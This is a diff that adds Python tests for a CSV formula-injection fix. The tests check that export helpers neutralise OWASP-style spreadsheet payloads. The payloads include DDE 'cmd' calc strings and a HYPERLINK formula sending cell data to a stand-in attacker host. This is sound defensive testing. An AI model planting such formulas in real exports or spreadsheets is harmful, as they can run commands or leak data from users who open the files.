@@ -186,3 +186,76 @@ def test_review_config_rejects_oversize_before_buffering(env, monkeypatch):
     r = asyncio.run(go())
     assert r.status_code == 413
     assert -1 not in reads                          # never an unbounded read()
+
+
+# ── VAPT-015: CSV formula injection ───────────────────────────────────────────
+
+@pytest.mark.parametrize("payload", [
+    "=1+1", "+cmd|' /C calc'!A0", "-2+3+cmd|' /C calc'!A0", "@SUM(A1)", "\t=1+1", "\r=1",
+    "|cmd", "cmd|' /C calc'!A0", "MSEXCEL|'\\..\\..\\cmd'!''", '=HYPERLINK("http://x","y")',
+])
+def test_neutralize_text_covers_owasp_set(payload):
+    from core.excel_safety import neutralize_text
+    from core.security_utils import csv_safe
+    assert neutralize_text(payload) == "'" + payload
+    assert csv_safe(payload) == "'" + payload
+
+
+@pytest.mark.parametrize("value", ["-5", "+3.2", "-0.5", "1e-3", "-", "Acme Corp", "a=b", "2+3", "", None, 42, 3.5])
+def test_neutralize_text_leaves_numbers_and_plain_text(value):
+    from core.excel_safety import neutralize_text
+    assert neutralize_text(value) == value
+
+
+def test_every_csv_writer_in_app_and_core_is_neutralised():
+    """Static guard: any function in app.py / core/ that builds a csv.writer or
+    csv.DictWriter must call one of the neutralising helpers."""
+    import ast
+    from pathlib import Path
+    root = Path(app_module.__file__).resolve().parent
+    helpers = {"neutralize_text", "neutralize_row", "csv_safe"}
+    bad = []
+    for path in [root / "app.py", *sorted((root / "core").rglob("*.py"))]:
+        tree = ast.parse(path.read_text(encoding="utf-8"))
+        for fn in ast.walk(tree):
+            if not isinstance(fn, (ast.FunctionDef, ast.AsyncFunctionDef)):
+                continue
+            calls = [n for n in ast.walk(fn) if isinstance(n, ast.Call)]
+            names = {getattr(c.func, "attr", None) or getattr(c.func, "id", None) for c in calls}
+            if names & {"writer", "DictWriter"} and any(
+                    isinstance(c.func, ast.Attribute) and isinstance(c.func.value, ast.Name)
+                    and c.func.value.id == "csv" for c in calls):
+                if not names & helpers:
+                    bad.append(f"{path.relative_to(root)}:{fn.lineno} {fn.name}")
+    assert bad == [], f"CSV writer without formula neutralisation: {bad}"
+
+
+def test_kg_module_csv_export_is_neutralised(env, monkeypatch):
+    import csv
+    import json
+    import sqlite3
+    import time
+    import core.knowledge_base as kbmod
+    monkeypatch.setattr(kbmod.KnowledgeBase, "iter_entries", lambda self, *a, **k: iter([]))
+    module = f"Mod{uuid.uuid4().hex[:6]}"
+    payload = '=HYPERLINK("http://attacker.invalid/?d="&A2,"Open")'
+
+    async def go():
+        _u, h = await _user("super_admin")
+        con = sqlite3.connect(str(_database.DB_PATH))
+        now = time.time()
+        con.execute("INSERT INTO kg_entities (id,type,name,props_json,project_id,created_at) VALUES (?,?,?,?,?,?)",
+                    ("m1", "module", module, "{}", "", now))
+        con.execute("INSERT INTO kg_entities (id,type,name,props_json,project_id,created_at) VALUES (?,?,?,?,?,?)",
+                    ("t1", "test_case", payload, json.dumps({"test_data": "-2+3+cmd|' /C calc'!A0"}), "1", now))
+        con.execute("INSERT INTO kg_edges (from_id,to_id,relation,weight,created_at) VALUES (?,?,?,?,?)",
+                    ("t1", "m1", "BELONGS_TO", 1.0, now))
+        con.commit()
+        con.close()
+        async with _client() as c:
+            return await c.get(f"/api/knowledge-graph/modules/{module}/test-cases/download?fmt=csv", headers=h)
+    r = asyncio.run(go())
+    assert r.status_code == 200, r.text
+    rows = list(csv.DictReader(io.StringIO(r.text)))
+    assert rows[0]["Test Case"] == "'" + payload
+    assert rows[0]["Test Data"].startswith("'-2+3+cmd|")
